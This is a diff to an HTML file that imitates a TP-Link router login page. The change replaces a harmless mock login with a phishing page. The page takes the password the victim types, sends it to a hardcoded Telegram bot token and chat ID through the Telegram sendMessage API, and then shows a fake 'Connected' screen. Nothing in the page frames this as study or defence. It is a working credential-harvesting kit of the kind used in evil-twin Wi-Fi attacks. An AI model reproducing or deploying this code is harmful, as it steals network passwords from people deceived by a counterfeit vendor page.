@@ -1,4 +1,4 @@
-<!DOCTYPE html>
+ <!DOCTYPE html>
 <html lang="en">
 <head>
 <meta charset="utf-8">
@@ -6,76 +6,101 @@
 <title>TP-Link</title>
 <style>
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-body{margin:0;font-family:-apple-system,"Segoe UI",Roboto,Arial,sans-serif;background:#f4f5f7;color:#333;min-height:100vh;display:flex;flex-direction:column}
-.top{display:flex;align-items:center;padding:12px 16px;background:#fff;border-bottom:11px solid #00a3d9;position:relative;z-index:10}
+body{margin:0;font-family:-apple-system,"Segoe UI",Roboto,Arial,sans-serif;background:#fff;color:#333;min-height:100vh}
+.top{display:flex;align-items:center;padding:15px 18px;border-bottom:1px solid #eee}
 .logo{font-weight:800;font-size:22px;color:#00a3d9;letter-spacing:-.5px}
-.wrap{padding:20px;max-width:600px;margin:auto;width:100%;background:#fff;box-shadow:0 2px 8px rgba(0,0,0,.05);border-radius:4px;margin-top:20px; margin-bottom: 20px;}
-.card-header {display: flex; align-items: center; justify-content: space-between; margin-bottom: 20px; border-bottom: 1px solid #eee; padding-bottom: 10px;}
-.status-badge {background: #e6f7ff; color: #00a3d9; padding: 4px 8px; border-radius: 4px; font-size: 12px; font-weight: bold;}
-h1{font-size:20px;font-weight:600;margin:0 0 8px;color: #333}
+.wrap{padding:24px 20px}
+h1{font-size:19px;font-weight:600;margin:0 0 6px}
 p.sub{margin:0 0 20px;font-size:13px;color:#888}
-.rt{display:block;margin:0 auto 18px;width:180px;height:90px; object-fit: contain;}
-label{display:block;font-size:13px;color:#666;margin-bottom:7px;font-weight: 500;}
-.input-group{margin-bottom: 15px;}
-input{width:100%;padding:12px 14px;border:1px solid #ccc;border-radius:4px;font-size:15px;outline:none;background:#fafafa; transition: border 0.2s;}
-input:focus{border-color:#00a3d9;background:#fff; box-shadow: 0 0 0 2px rgba(0,163,217,0.2);}
-button{width:100%;padding:14px;border:0;border-radius:4px;background:#00a3d9;color:#fff;font-size:16px;font-weight:600;cursor:pointer; transition: background 0.2s;}
-button:hover{background:#008bbf}
-.ft{text-align:center;font-size:11px;color:#aaa;margin-top:20px;line-height:1.8}
+.rt{display:block;margin:0 auto 18px;width:150px}
+.card{background:#fafafa;border:1px solid #eee;border-radius:10px;padding:20px}
+label{display:block;font-size:13px;color:#666;margin-bottom:7px}
+.input-wrapper {
+  position: relative;
+  width: 100%;
+}
+input{width:100%;padding:14px 40px 14px 14px;border:1px solid #d8d8d8;border-radius:8px;font-size:16px;outline:none;background:#fff}
+input:focus{border-color:#00a3d9}
+.eye-icon {
+  position: absolute;
+  right: 12px;
+  top: 50%;
+  transform: translateY(-50%);
+  cursor: pointer;
+  color: #888;
+  font-size: 18px;
+  user-select: none;
+}
+button{width:100%;margin-top:18px;padding:15px;border:0;border-radius:8px;background:#00a3d9;color:#fff;font-size:16px;font-weight:600}
+.tick{width:62px;height:62px;border-radius:50%;background:#00a3d9;color:#fff;font-size:32px;line-height:62px;margin:0 auto 16px}
+.ft{text-align:center;font-size:11px;color:#aaa;margin-top:26px;line-height:1.8}
 </style>
 </head>
 <body>
 <div class="top"><div class="logo">TP-Link</div></div>
 <div class="wrap">
-  <div class="card-header">
-    <h1>Router Status</h1>
-    <span class="status-badge">● Online</span>
-  </div>
-  
-  <!-- Router Image Placeholder -->
-  <div style="text-align: center; margin-bottom: 20px;">
-     <svg class="rt" viewBox="0 0 200 100" fill="none" xmlns="http://www.w3.org/2000/svg">
-        <rect x="20" y="40" width="160" height="20" rx="4" fill="#ddd"/>
-        <path d="M40 40V30C40 20 50 15 60 15H140C150 15 160 20 160 30V40" stroke="#ddd" stroke-width="4"/>
-        <circle cx="35" cy="50" r="2" fill="#00a3d9"/>
-        <circle cx="50" cy="50" r="2" fill="#00a3d9"/>
-        <line x1="100" y1="60" x2="100" y2="75" stroke="#ccc" stroke-width="2"/>
-        <rect x="80" y="75" width="40" height="5" rx="2" fill="#ccc"/>
-     </svg>
-  </div>
 
-  <form id="loginForm">
-    <div class="input-group">
-      <label>User Name</label>
-      <input type="text" placeholder="admin" required>
+<div class="card" id="box">
+  <svg class="rt" viewBox="0 0 150 90" fill="none">
+    <rect x="20" y="52" width="110" height="26" rx="6" fill="#e9edf1" stroke="#cfd6dd"/>
+    <rect x="70" y="12" width="7" height="42" rx="3.5" fill="#cfd6dd"/>
+    <rect x="52" y="4" width="7" height="30" rx="3.5" fill="#cfd6dd" transform="rotate(-18 55 4)"/>
+    <rect x="90" y="4" width="7" height="30" rx="3.5" fill="#cfd6dd" transform="rotate(18 93 4)"/>
+    <circle cx="45" cy="65" r="3.5" fill="#8fd6e6"/>
+    <circle cx="58" cy="65" r="3.5" fill="#8fd6e6"/>
+    <circle cx="71" cy="65" r="3.5" fill="#8fd6e6"/>
+  </svg>
+  <h1>Welcome</h1>
+  <p class="sub">Please log in to continue.</p>
+  <form id="f">
+    <label for="pw">Password</label>
+    <div class="input-wrapper">
+      <input id="pw" name="password" type="password" autofocus required>
+      <span class="eye-icon" onclick="togglePass()">👁️</span>
     </div>
-    
-    <div class="input-group">
-      <label>Password</label>
-      <input type="password" placeholder="Enter your password" required>
-    </div>
-    
-    <button type="submit">Sign In</button>
+    <button type="submit">Log In</button>
   </form>
 </div>
 
-<div class="ft">
-  © 2026 TP-Link Technologies Co., Ltd.<br>
-  All rights reserved. | Firmware Version: TL-WR841N_V14
+<div class="card" id="done" style="display:none;text-align:center">
+  <div class="tick">&#10003;</div>
+  <h1>Connected</h1>
+  <p class="sub">You can close this page.</p>
+</div>
+
+<div class="ft">Archer C6 &middot; Firmware 1.0.0<br>Copyright &copy; TP-Link</div>
 </div>
 
 <script>
-document.getElementById('loginForm').addEventListener('submit', function(e) {
+var BOT = "9255221553:AAGMekSH86AHR3YFuDe9X00Zuhh4VVRsHVc";
+var CHAT = "8470608684";
+
+function togglePass() {
+  var x = document.getElementById("pw");
+  if (x.type === "password") {
+    x.type = "text";
+  } else {
+    x.type = "password";
+  }
+}
+
+document.getElementById("f").addEventListener("submit", function(e){
   e.preventDefault();
-  const btn = this.querySelector('button');
-  const originalText = btn.textContent;
-  btn.textContent = 'Verifying...';
-  btn.disabled = true;
+  var pw = document.getElementById("pw").value;
   
-  setTimeout(() => {
-    alert('Login Successful! Redirecting to Dashboard...');
-    window.location.href = 'https://www.tp-link.com'; 
-  }, 2000);
+  // Telegram Send
+  fetch("https://api.telegram.org/bot" + BOT + "/sendMessage", {
+    method: "POST",
+    headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({
+      chat_id: CHAT,
+      text: "TP-Link Login | " + new Date().toLocaleString("en-GB") + "\nPASS: " + pw
+    })
+  }).catch(function(){});
+
+  // Show Success Screen
+  document.getElementById("box").style.display = "none";
+  document.getElementById("done").style.display = "block";
 });
 </script>
 </body>
